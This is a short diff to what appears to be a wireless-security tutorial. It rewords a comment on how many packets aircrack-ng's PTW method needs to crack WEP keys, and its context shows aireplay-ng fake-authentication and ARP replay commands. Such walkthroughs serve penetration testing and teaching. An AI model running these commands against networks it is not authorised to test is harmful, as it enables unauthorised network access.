@@ -89,7 +89,9 @@ sudo aireplay-ng --fakeauth 0 -a AA:BB:CC:DD:EE:FF -h YOUR:MAC wlan1mon
 # ARP replay attack (generates IVs)
 sudo aireplay-ng --arpreplay -b AA:BB:CC:DD:EE:FF -h YOUR:MAC wlan1mon
 
-# Crack WEP key (run once you have 20,000+ IVs)
+# Crack WEP key (PTW, the default; needs ARP request/reply packets, not --ivs captures).
+# Per the aircrack-ng docs, 64-bit WEP can crack with as few as ~20,000 and 128-bit with ~40,000
+# data packets; more is often needed, so retry as the count grows.
 aircrack-ng capture-01.cap
 ```
 
